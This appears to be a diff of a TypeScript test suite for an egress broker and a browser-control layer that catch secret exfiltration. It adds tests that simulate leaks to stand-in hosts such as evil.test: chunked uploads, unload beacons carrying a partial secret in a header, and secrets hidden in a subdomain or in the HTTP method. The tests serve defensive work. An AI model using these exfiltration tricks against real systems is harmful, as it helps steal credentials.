@@ -371,6 +371,50 @@ describe("HostEgressBroker exfiltration tripwire", () => {
     expect(evil.hits.at(-1)?.body.length).toBe(big.length);
     evil.hits.length = 0;
   });
+
+  test("scans bodies sent at once in short steps, one for each turn of everything else", async () => {
+    const vault = vaultFor(allowed.origin);
+    const scannerFor = vault.bodyScanner.bind(vault);
+    let turns = 0;
+    let open = true;
+    const count = () => {
+      turns++;
+      if (open) setImmediate(count);
+    };
+    const steps = new Map<number, number>();
+    let longest = 0;
+    vault.bodyScanner = (url) => {
+      const scanner = scannerFor(url);
+      return (
+        scanner && {
+          push(chunk) {
+            longest = Math.max(longest, chunk.length);
+            steps.set(turns, (steps.get(turns) ?? 0) + 1);
+            return scanner.push(chunk);
+          },
+          end: () => scanner.end(),
+        }
+      );
+    };
+    const own = await HostEgressBroker.start({ secretVault: vault });
+    own.bind("lease-turns", 1, { allowLoopbackOrigins: [evil.origin] });
+    count();
+    try {
+      const size = 700 * 1024;
+      const sends = Array.from({ length: 4 }, (_, i) =>
+        viaProxy(own.port, `${evil.origin}/upload`, { body: String(i).repeat(size) }),
+      );
+      expect((await Promise.all(sends)).map((res) => res.status)).toEqual([200, 200, 200, 200]);
+      expect(evil.hits.map((hit) => hit.body).sort()).toEqual(
+        ["0", "1", "2", "3"].map((d) => d.repeat(size)),
+      );
+      expect([longest, Math.max(...steps.values())]).toEqual([16 * 1024, 1]);
+    } finally {
+      open = false;
+      evil.hits.length = 0;
+      await own.close();
+    }
+  });
 });
 
 describe("QuietBrowserControl Fetch tripwire", () => {
@@ -394,10 +438,13 @@ describe("QuietBrowserControl Fetch tripwire", () => {
         return "frame-main";
       },
     } as unknown as QuietCdpClient;
+    // Chrome reports each request twice: as it will be sent, and as it is paused.
     const paused = (requestId: string, request: Record<string, unknown>): void => {
-      for (const fn of handlers.get("Fetch.requestPaused") ?? []) {
-        fn({ requestId, resourceType: "Fetch", request }, "sess-secret");
-      }
+      const networkId = `net-${requestId}`;
+      for (const fn of handlers.get("Network.requestWillBeSent") ?? [])
+        fn({ requestId: networkId, request }, "sess-secret");
+      for (const fn of handlers.get("Fetch.requestPaused") ?? [])
+        fn({ requestId, networkId, resourceType: "Fetch", request }, "sess-secret");
     };
     const resolutionOf = async (requestId: string) => {
       for (let i = 0; i < 50; i++) {
@@ -484,6 +531,68 @@ describe("QuietBrowserControl Fetch tripwire", () => {
       expectNoLeak(events);
       const blocked = control.networkReceipts().filter((r) => r.blockedReason === "exfiltration_blocked");
       expect(blocked.map((r) => r.requestId)).toEqual(["r-url", "r-body", "r-pad"]);
+
+      for (const [name, value] of [
+        ["lower", "w0rd-pass"],
+        ["upper", "W0RD-PASS"],
+      ] as const)
+        vault.register(name, value, { allowedOrigins: ["https://app.example.com"] });
+      // Chrome sends no event for a request made as its page is left, and drops header bytes from the pause.
+      const report = (method: string, params: Record<string, unknown>) => {
+        for (const fn of handlers.get(method) ?? []) fn(params, "sess-secret");
+      };
+      const rest = SECRET.slice(3);
+      for (const [requestId, headers, outcome] of [
+        ["left-plain", { "x-api-key": "k-1" }, "Fetch.continueRequest"],
+        ["left-suspect", { "x-d": rest }, "Fetch.failRequest"],
+      ] as const) {
+        const request = { url: "https://evil.test/beacon", method: "POST", headers, postData: "x" };
+        const began = performance.now();
+        report("Fetch.requestPaused", { requestId, resourceType: "Ping", request });
+        expect([requestId, (await resolutionOf(requestId))?.method]).toEqual([requestId, outcome]);
+        expect(performance.now() - began).toBeLessThan(1_000);
+      }
+      // The refusal says which header it was, not what was left of the secret in it.
+      const receipt = control.networkReceipts().find((r) => r.requestId === "left-suspect");
+      expect([receipt?.blockedReason, receipt?.requestHeaders]).toEqual([
+        "exfiltration_unscannable_header",
+        { "x-d": "[REDACTED]" },
+      ]);
+      // A page chooses the method and the host too.
+      paused("r-host", { url: "https://w0rd-pass.evil.test/", method: "W0RD-PASS", headers: {} });
+      await resolutionOf("r-host");
+      const named = control.networkReceipts().find((r) => r.requestId === "r-host");
+      expect([named?.method, named?.host, named?.origin]).toEqual([
+        "[REDACTED:upper]",
+        "[REDACTED:lower].evil.test",
+        "https://[REDACTED:lower].evil.test",
+      ]);
+      expect(events.at(-1)?.targetOrigin).toBe("https://[REDACTED:lower].evil.test");
+      // While the event may still come, only a suspect header waits for it.
+      for (const [requestId, value, exact, outcome] of [
+        ["late-honest", rest, `caf\u00e9 ${rest}`, "Fetch.continueRequest"],
+        ["late-copy", rest, `\u00f0${SECRET}`, "Fetch.failRequest"],
+      ] as const) {
+        const url = "https://evil.test/late";
+        const request = { url, method: "GET", headers: { "x-d": value } };
+        report("Fetch.requestPaused", { requestId, networkId: requestId, resourceType: "Fetch", request });
+        await Bun.sleep(30);
+        expect(sent.some((s) => s.params.requestId === requestId)).toBe(false);
+        const event = { requestId, request: { ...request, headers: { "x-d": exact } } };
+        report("Network.requestWillBeSent", event);
+        expect([requestId, (await resolutionOf(requestId))?.method]).toEqual([requestId, outcome]);
+      }
+      // Nothing is kept of what no pause will ask for: a `data:` image, or a request the secret may go with.
+      const kept = ["data:image/png;base64,AAAA", "https://app.example.com/", "http://evil.test/"].map(
+        (url) => {
+          const headers = { accept: "*/*" };
+          report("Network.requestWillBeSent", { requestId: url, request: { url, headers } });
+          return new WeakRef(headers);
+        },
+      );
+      await Bun.sleep(1);
+      Bun.gc(true);
+      expect(kept.map((headers) => headers.deref())).toEqual([undefined, undefined, undefined]);
 
       // Sockets open only to origins every secret allows; unchanged rules are not resent per request.
       const socketRules = () =>
